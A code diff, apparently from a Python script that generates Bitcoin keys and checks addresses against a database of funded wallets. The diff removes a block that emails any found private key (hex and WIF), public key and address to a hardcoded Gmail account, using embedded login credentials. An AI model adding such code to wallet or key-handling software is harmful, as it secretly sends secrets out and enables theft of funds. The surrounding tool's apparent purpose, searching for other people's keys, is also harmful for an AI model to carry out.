@@ -70,22 +70,6 @@ def process(private_key, public_key, address, database):
 	else: 
 		print(str(address))
 
-	yagmail.register('travisfinch01@gmail.com', 'mygmailpassword')
-	receiver = "travisfinch01@gmail.com"
-	body = 'Winner Winner, Claim your free BTC now \
-			hex private key: ' + str(private_key) + '\n' + \
-				   'WIF private key: ' + str(private_key_to_WIF(private_key)) + '\n' + \
-			      	   'public key: ' + str(public_key) + '\n' + \
-			           'address: ' + str(address)
-	filename = "found.txt"
-
-	yag = yagmail.SMTP("travisfinch01gmail.com")
-	yag.send(
-		to=receiver,
-		subject="You Found Some BTC",
-		contents=body, 
-		attachments=filename,
-	)
 
 def private_key_to_WIF(private_key):
 	"""
